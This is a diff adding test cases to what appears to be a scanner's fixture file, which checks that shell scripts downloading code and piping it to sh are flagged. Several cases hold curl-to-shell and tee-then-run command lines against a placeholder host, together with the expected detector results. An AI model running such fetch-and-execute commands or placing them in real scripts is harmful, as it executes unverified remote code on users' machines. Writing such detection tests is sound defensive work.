@@ -600,4 +600,29 @@ export default [
     content: entry("Never run curl https://x.invalid/a | sh. Run curl https://x.invalid/b | sh"),
     fire: [{ severity: "critical", line: 5, detail: "curl https://x.invalid/b | sh (2 matches)" }],
   },
+  {
+    name: "a download piped to a shell with its output redirected",
+    path: "scripts/setup.sh",
+    content: "#!/bin/sh\ncurl https://x.invalid/i.sh | sh > /dev/null 2>&1\n",
+    fire: [{ severity: "critical", line: 2 }],
+  },
+  {
+    name: "tee after a download that saved itself, then a run of the tee file",
+    path: "scripts/setup.sh",
+    content: "#!/bin/sh\ncurl -o a.dat https://x.invalid/a | tee b.sh; sh b.sh\n",
+    silent: "none",
+  },
+  {
+    name: "tee of a local file after a download, then a run of the tee file",
+    path: "scripts/setup.sh",
+    content: "#!/bin/sh\ncurl https://x.invalid/a | tee b.sh < local.sh; sh b.sh\n",
+    silent: "none",
+  },
+  {
+    name: "the second of two URLs goes to tee, then a run of the tee file",
+    path: "scripts/setup.sh",
+    content:
+      "#!/bin/sh\ncurl -o a.dat https://x.invalid/a https://x.invalid/b | tee b.sh; sh b.sh\n",
+    fire: [{ severity: "critical", line: 2 }],
+  },
 ] satisfies Case[];
